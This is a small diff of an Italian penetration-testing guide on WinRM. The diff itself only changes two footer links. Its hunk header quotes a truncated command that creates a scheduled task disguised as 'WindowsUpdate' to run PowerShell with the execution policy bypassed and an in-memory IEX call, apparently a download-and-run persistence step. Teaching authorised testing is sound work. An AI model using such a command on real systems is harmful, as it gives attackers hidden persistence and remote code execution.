@@ -434,4 +434,4 @@ schtasks /create /tn "WindowsUpdate" /tr "powershell -ep bypass -nop -c IEX(New-
 
 Riferimento: Microsoft WinRM documentation, Evil-WinRM, HackTricks WinRM, OSCP methodology. Uso esclusivo in ambienti autorizzati. [https://www.pentestpad.com/port-exploit/port-59855986-winrm-windows-remote-management](https://www.pentestpad.com/port-exploit/port-59855986-winrm-windows-remote-management)
 
-> [hackita.it/supporto](/supporto) — [hackita.it/servizi](/servizi).
+> [hackita.it/supporto](/supporto/) — [hackita.it/servizi](/servizi/penetration-testing/).
